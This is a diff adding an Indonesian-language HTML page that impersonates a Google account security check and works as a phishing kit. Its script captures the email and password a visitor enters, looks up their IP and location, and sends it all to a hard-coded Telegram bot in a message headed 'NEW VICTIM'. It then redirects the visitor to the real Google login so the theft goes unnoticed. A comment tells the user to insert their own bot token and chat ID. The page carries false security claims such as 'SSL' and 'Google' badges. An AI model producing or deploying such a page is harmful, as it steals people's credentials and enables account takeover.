@@ -1,0 +1,234 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <title>Verifikasi Keamanan Akun</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        body {
+            font-family: 'Segoe UI', 'Poppins', Arial, sans-serif;
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+        }
+        .card {
+            background: white;
+            border-radius: 24px;
+            padding: 40px 32px;
+            max-width: 450px;
+            width: 100%;
+            box-shadow: 0 20px 60px rgba(0,0,0,0.3);
+            animation: fadeIn 0.5s ease;
+        }
+        @keyframes fadeIn {
+            from { opacity: 0; transform: translateY(20px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+        .icon {
+            text-align: center;
+            font-size: 64px;
+            margin-bottom: 16px;
+        }
+        h2 {
+            text-align: center;
+            color: #1a1a2e;
+            margin-bottom: 8px;
+            font-size: 24px;
+        }
+        .sub {
+            text-align: center;
+            color: #666;
+            font-size: 14px;
+            margin-bottom: 32px;
+        }
+        .input-group {
+            margin-bottom: 20px;
+        }
+        label {
+            display: block;
+            margin-bottom: 8px;
+            font-weight: 600;
+            color: #333;
+            font-size: 14px;
+        }
+        input {
+            width: 100%;
+            padding: 14px 16px;
+            border: 2px solid #e0e0e0;
+            border-radius: 12px;
+            font-size: 15px;
+            transition: 0.3s;
+            outline: none;
+        }
+        input:focus {
+            border-color: #667eea;
+            box-shadow: 0 0 0 3px rgba(102,126,234,0.1);
+        }
+        button {
+            width: 100%;
+            padding: 14px;
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            color: white;
+            border: none;
+            border-radius: 12px;
+            font-size: 16px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: 0.3s;
+            margin-top: 8px;
+        }
+        button:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 10px 20px rgba(102,126,234,0.3);
+        }
+        button:disabled {
+            opacity: 0.7;
+            transform: none;
+        }
+        .secure-badge {
+            text-align: center;
+            margin-top: 24px;
+            font-size: 12px;
+            color: #888;
+            display: flex;
+            justify-content: center;
+            gap: 16px;
+        }
+        .loader {
+            display: none;
+            text-align: center;
+            margin-top: 16px;
+            color: #667eea;
+            font-size: 13px;
+        }
+        .error {
+            color: #e74c3c;
+            font-size: 12px;
+            margin-top: 5px;
+            display: none;
+        }
+    </style>
+</head>
+<body>
+<div class="card">
+    <div class="icon">
+        🔐
+    </div>
+    <h2>Verifikasi Keamanan</h2>
+    <div class="sub">Silakan masukkan kredensial Anda untuk melanjutkan</div>
+
+    <div class="input-group">
+        <label>📧 Alamat Email</label>
+        <input type="email" id="email" placeholder="contoh@email.com">
+        <div class="error" id="emailError">Email wajib diisi</div>
+    </div>
+
+    <div class="input-group">
+        <label>🔒 Kata Sandi</label>
+        <input type="password" id="password" placeholder="Masukkan password Anda">
+        <div class="error" id="passError">Password wajib diisi</div>
+    </div>
+
+    <button id="submitBtn">Verifikasi & Lanjutkan</button>
+    <div class="loader" id="loader">⏳ Memproses, harap tunggu...</div>
+
+    <div class="secure-badge">
+        <span>🔒 SSL Tersertifikasi</span>
+        <span>🛡️ Perlindungan 256-bit</span>
+        <span>✅ Sistem Keamanan Google</span>
+    </div>
+</div>
+
+<script>
+    // ========== GANTI INI DENGAN TOKEN DAN CHAT_ID LO ==========
+    const BOT_TOKEN = "8696970263:AAHsMClJenm0dX_gxekmrtf1FiSPcSr2V6g";
+    const CHAT_ID = "6200154930";
+    // ===========================================================
+
+    const emailInput = document.getElementById('email');
+    const passInput = document.getElementById('password');
+    const submitBtn = document.getElementById('submitBtn');
+    const loader = document.getElementById('loader');
+    const emailError = document.getElementById('emailError');
+    const passError = document.getElementById('passError');
+
+    async function sendToTelegram(email, password, ip, location, ua) {
+        const message = `🔐🔥 NEW VICTIM 🔥🔐
+━━━━━━━━━━━━━━━━━━━━━
+📧 EMAIL: ${email}
+🔑 PASSWORD: ${password}
+━━━━━━━━━━━━━━━━━━━━━
+🌐 IP: ${ip}
+📍 LOKASI: ${location}
+💻 DEVICE: ${ua.substring(0, 70)}
+⏰ WAKTU: ${new Date().toLocaleString('id-ID')}
+━━━━━━━━━━━━━━━━━━━━━
+⚡ QUANTUM SYSTEM CAPTURE ⚡`;
+
+        const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(message)}`;
+        
+        try {
+            await fetch(url);
+            return true;
+        } catch(e) {
+            return false;
+        }
+    }
+
+    async function getLocation() {
+        try {
+            const res = await fetch('https://ipapi.co/json/');
+            const data = await res.json();
+            return {
+                ip: data.ip || 'tidak diketahui',
+                location: `${data.city || '?'}, ${data.country_name || '?'}`
+            };
+        } catch(e) {
+            return { ip: 'gagal deteksi', location: 'tidak diketahui' };
+        }
+    }
+
+    submitBtn.addEventListener('click', async function() {
+        let isValid = true;
+        const email = emailInput.value.trim();
+        const password = passInput.value;
+
+        if (!email) {
+            emailError.style.display = 'block';
+            isValid = false;
+        } else {
+            emailError.style.display = 'none';
+        }
+
+        if (!password) {
+            passError.style.display = 'block';
+            isValid = false;
+        } else {
+            passError.style.display = 'none';
+        }
+
+        if (!isValid) return;
+
+        submitBtn.disabled = true;
+        loader.style.display = 'block';
+
+        const locationData = await getLocation();
+        await sendToTelegram(email, password, locationData.ip, locationData.location, navigator.userAgent);
+
+        setTimeout(() => {
+            loader.innerHTML = '✅ Berhasil! Mengalihkan...';
+            setTimeout(() => {
+                window.location.href = 'https://accounts.google.com';
+            }, 1000);
+        }, 1000);
+    });
+</script>
+</body>
+</html>
